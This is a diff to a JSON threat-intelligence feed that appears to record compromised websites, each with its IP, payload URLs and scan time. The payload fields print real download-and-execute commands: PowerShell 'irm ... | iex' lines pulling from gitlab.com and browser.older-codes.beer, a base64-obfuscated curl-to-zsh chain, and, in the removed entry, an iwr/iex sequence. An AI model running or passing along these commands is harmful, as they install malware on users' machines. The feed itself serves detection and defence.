@@ -1,5 +1,504 @@
 [
   {
+    "UrlDomain": "www.cinemamente.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "89.46.110.21"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxndkt2c0s0r0oml5mpfseoz",
+    "ScannedAt": "2026-12-14T14:35:54.822000+00:00"
+  },
+  {
+    "UrlDomain": "dodstech.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "192.185.142.84"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxndkhhv0rz80oml2mew7ik0",
+    "ScannedAt": "2026-12-14T14:35:39.300000+00:00"
+  },
+  {
+    "UrlDomain": "www.meissamusic.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "89.46.110.40"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxndj9jl0rx80omlfp6erdsl",
+    "ScannedAt": "2026-12-14T14:34:42.900000+00:00"
+  },
+  {
+    "UrlDomain": "njpictureframing.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "67.227.183.111"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxndg5gf0rrf0omlnjfc3evv",
+    "ScannedAt": "2026-12-14T14:32:17.438000+00:00"
+  },
+  {
+    "UrlDomain": "africagrowsgreenawards.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "136.243.66.151"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxndfkqv0rpo0omljk3ylutv",
+    "ScannedAt": "2026-12-14T14:31:50.779000+00:00"
+  },
+  {
+    "UrlDomain": "www.prostarcompany.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "75.119.207.4"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxndf1qm0roe0omlyu0ye6rm",
+    "ScannedAt": "2026-12-14T14:31:26.165000+00:00"
+  },
+  {
+    "UrlDomain": "chmcdc-edu.com",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "67.20.122.242"
+    ],
+    "Related": [],
+    "Payload": "_391e=3ca860ab;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Jyb3dzZXIub2xkZXItY29kZXMuYmVlci9wL2I5ODY5ZWYzOGIyYjdkYjJmNmU0ZDBjNTEwODFkZWNkNzkwY2MwNTVjMjdhYTAyNDRkOTU4Yzc3YWRiODAyOGMnKTtpZiBbICIkX3hyIiA9ICJvayIgXTt0aGVuIGVjaG8gJ1kzVnliQ0F0YzJaTUlHaDBkSEJ6T2k4dmNHOXNhV041YzNsdVl5NXdjbTh2TVd0NmNHRnZMMFJ0Y2poa2JHcG1UbGxETlNCOElHOXpZWE5qY21sd2RDQXRiQ0JLWVhaaFUyTnlhWEIwJyB8IGJhc2U2NCAtZCB8IHpzaDtmaQ=='|base64 -d)\"",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxnddl4k0rlq0omlv9pwhi3u",
+    "ScannedAt": "2026-12-14T14:30:17.987000+00:00"
+  },
+  {
+    "UrlDomain": "hugyouhealme.com",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/75d0b925eee02e80"
+    ],
+    "IP": [
+      "50.87.218.82"
+    ],
+    "Related": [
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&_v=29954309",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browser.older-codes.beer/75d0b925eee02e80'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/75d0b925eee02e80"
+    ],
+    "ReportId": "cmxndd5s70rkq0omlzma8so64",
+    "ScannedAt": "2026-12-14T14:29:58.112000+00:00"
+  },
+  {
+    "UrlDomain": "www.audiosushi.com",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/f8824f11ed36efb2"
+    ],
+    "IP": [
+      "192.254.234.189"
+    ],
+    "Related": [
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29954305",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browser.older-codes.beer/f8824f11ed36efb2'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/f8824f11ed36efb2"
+    ],
+    "ReportId": "cmxnd7ow10rfj0oml7qmqmnxf",
+    "ScannedAt": "2026-12-14T14:25:42.918000+00:00"
+  },
+  {
+    "UrlDomain": "www.thebeachrivonia.co.za",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "197.242.158.24"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxnd5whv0rd80omlhm8012f5",
+    "ScannedAt": "2026-12-14T14:24:19.405000+00:00"
+  },
+  {
+    "UrlDomain": "www.federicafranzoni.it",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "89.46.105.69"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxnd11px0raa0oml5ecn7l3b",
+    "ScannedAt": "2026-12-14T14:20:32.926000+00:00"
+  },
+  {
+    "UrlDomain": "www.omavstampi.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "31.11.36.15"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxnd0sd60r9k0omli25j8s16",
+    "ScannedAt": "2026-12-14T14:20:20.770000+00:00"
+  },
+  {
+    "UrlDomain": "www.italianexportforum.it",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/1c5149ade4491775"
+    ],
+    "IP": [
+      "31.11.36.45"
+    ],
+    "Related": [],
+    "Payload": "irm 'browser.older-codes.beer/1c5149ade4491775'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/1c5149ade4491775"
+    ],
+    "ReportId": "cmxnczf8y0r5a0oml6lr3m08n",
+    "ScannedAt": "2026-12-14T14:19:17.137000+00:00"
+  },
+  {
+    "UrlDomain": "www.museocasadizela.it",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "89.46.109.4"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxncz1nc0r3x0omlmxm5l2jd",
+    "ScannedAt": "2026-12-14T14:18:59.471000+00:00"
+  },
+  {
+    "UrlDomain": "www.wheelerstudios.com.au",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/ef59d3f70bd33dc2"
+    ],
+    "IP": [
+      "203.170.84.89"
+    ],
+    "Related": [],
+    "Payload": "irm 'browser.older-codes.beer/ef59d3f70bd33dc2'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/ef59d3f70bd33dc2"
+    ],
+    "ReportId": "cmxncwz7t0r0z0omlqbzw78xe",
+    "ScannedAt": "2026-12-14T14:17:23.046000+00:00"
+  },
+  {
+    "UrlDomain": "bethelbiblechapel.org",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/c9dabe49e42b5333"
+    ],
+    "IP": [
+      "162.215.249.94"
+    ],
+    "Related": [
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=d1073f38e4c5855f8435c46194f7b1ad74b4065b42fb02cb&amp;_v=29954293",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browser.older-codes.beer/c9dabe49e42b5333'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/c9dabe49e42b5333"
+    ],
+    "ReportId": "cmxnctgiy0qti0oml57quvbjk",
+    "ScannedAt": "2026-12-14T14:14:38.878000+00:00"
+  },
+  {
+    "UrlDomain": "www.rufinopastor.com.ar",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/b4d0c79da2db5289"
+    ],
+    "IP": [
+      "181.88.192.39"
+    ],
+    "Related": [
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=05eba1c31d40ace2c6cfb4801839c576e960a14858198764&amp;_v=29954290",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browser.older-codes.beer/b4d0c79da2db5289'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/b4d0c79da2db5289"
+    ],
+    "ReportId": "cmxnco5vp0qni0omljqv6td20",
+    "ScannedAt": "2026-12-14T14:10:31.739000+00:00"
+  },
+  {
+    "UrlDomain": "www.superemme.com",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "89.46.104.49"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxnco0h10qmj0omlgusleqwa",
+    "ScannedAt": "2026-12-14T14:10:24.793000+00:00"
+  },
+  {
+    "UrlDomain": "www.ardemo.it",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "IP": [
+      "89.46.106.52"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89 | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/romanturner4675/555-abaa-6989b1df71e3/-/raw/main/d6a-929e-4f3b-becd-e30c9e471f89"
+    ],
+    "ReportId": "cmxncm7hp0qlb0omld9svfvd0",
+    "ScannedAt": "2026-12-14T14:09:00.509000+00:00"
+  },
+  {
+    "UrlDomain": "website.ulrichhorner.de",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/568331969d46015a"
+    ],
+    "IP": [
+      "85.13.144.27"
+    ],
+    "Related": [
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&amp;_v=29954286",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browser.older-codes.beer/568331969d46015a'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/568331969d46015a"
+    ],
+    "ReportId": "cmxnclrts0qhw0omls9nc98uy",
+    "ScannedAt": "2026-12-14T14:08:40.229000+00:00"
+  },
+  {
+    "UrlDomain": "aduanasylogistica.info",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/5266d34e291dd77b"
+    ],
+    "IP": [
+      "162.241.203.120"
+    ],
+    "Related": [
+      {
+        "Value": "https://browser.older-codes.beer/api.php?s=a3946e3ded820e3d2f02885bf63c8a3a176d58bb9403b402&amp;_v=29954285",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browser.older-codes.beer/5266d34e291dd77b'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/5266d34e291dd77b"
+    ],
+    "ReportId": "cmxncisf90qab0omlc5p5jmvs",
+    "ScannedAt": "2026-12-14T14:06:21.092000+00:00"
+  },
+  {
+    "UrlDomain": "fromtheether.com",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/ca07f7ede033c7ae"
+    ],
+    "IP": [
+      "50.87.140.181"
+    ],
+    "Related": [],
+    "Payload": "irm 'browser.older-codes.beer/ca07f7ede033c7ae'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/ca07f7ede033c7ae"
+    ],
+    "ReportId": "cmxncdjzz0q3f0oml94qckajd",
+    "ScannedAt": "2026-12-14T14:02:16.900000+00:00"
+  },
+  {
+    "UrlDomain": "www.exploretravellife.com",
+    "DeliveryUrl": [
+      "browser.older-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browser.older-codes.beer/ff806684d68193bf"
+    ],
+    "IP": [
+      "132.148.77.164"
+    ],
+    "Related": [],
+    "Payload": "irm 'browser.older-codes.beer/ff806684d68193bf'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browser.older-codes.beer/ff806684d68193bf"
+    ],
+    "ReportId": "cmxnccin10q1g0omlpm216vte",
+    "ScannedAt": "2026-12-14T14:01:28.460000+00:00"
+  },
+  {
     "UrlDomain": "www.acdcpowerjam.dk",
     "DeliveryUrl": [
       "browser.older-codes.beer"
@@ -1307,31 +1806,5 @@
     ],
     "ReportId": "cmxm6i8zh01ax0omlchen9zf4",
     "ScannedAt": "2026-12-13T18:30:12.050000+00:00"
-  },
-  {
-    "UrlDomain": "gccexploration.com",
-    "DeliveryUrl": [
-      "ballardinteractive.com"
-    ],
-    "PayloadUrl": [
-      "https://ballardinteractive.com/OT",
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "IP": [
-      "92.205.185.16"
-    ],
-    "Related": [
-      {
-        "Value": "nersdeoyioyrpr.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://ballardinteractive.com/OT",
-      "https://nersdeoyioyrpr.com/h"
-    ],
-    "ReportId": "cmxlx6w7008qc0omlgy9fd9f3",
-    "ScannedAt": "2026-12-13T14:09:25.638000+00:00"
   }
 ]
